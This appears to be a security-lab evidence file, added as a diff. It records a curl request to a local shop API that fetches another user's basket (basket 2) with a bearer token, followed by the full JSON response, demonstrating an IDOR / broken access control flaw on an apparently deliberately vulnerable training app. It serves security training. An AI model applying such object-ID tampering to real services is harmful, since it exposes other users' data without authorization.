@@ -1,0 +1,51 @@
+# A01 Broken Access Control  --  IDOR / BOLA  (tool: curl)
+
+$ curl -s http://localhost:3000/rest/basket/2 -H 'Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJ...'
+{
+    "status": "success",
+    "data": {
+        "id": 2,
+        "coupon": null,
+        "UserId": 2,
+        "createdAt": "2026-12-27T08:33:17.361Z",
+        "updatedAt": "2026-12-27T08:33:17.361Z",
+        "Products": [
+            {
+                "id": 4,
+                "name": "Raspberry Juice (1000ml)",
+                "description": "Made from blended Raspberry Pi, water and sugar.",
+                "price": 4.99,
+                "deluxePrice": 4.99,
+                "image": "raspberry_juice.jpg",
+                "alternateImages": [
+                    {
+                        "file": "raspberry_juice-1x.avif",
+                        "format": "image/avif",
+                        "density": "1x"
+                    },
+                    {
+                        "file": "raspberry_juice-2x.avif",
+                        "format": "image/avif",
+                        "density": "2x"
+                    },
+                    {
+                        "file": "raspberry_juice-3x.avif",
+                        "format": "image/avif",
+                        "density": "3x"
+                    }
+                ],
+                "createdAt": "2026-12-27T08:33:16.885Z",
+                "updatedAt": "2026-12-27T08:33:16.885Z",
+                "deletedAt": null,
+                "BasketItem": {
+                    "ProductId": 4,
+                    "BasketId": 2,
+                    "id": 4,
+                    "quantity": 2,
+                    "createdAt": "2026-12-27T08:33:17.493Z",
+                    "updatedAt": "2026-12-27T08:33:17.493Z"
+                }
+            }
+        ]
+    }
+}
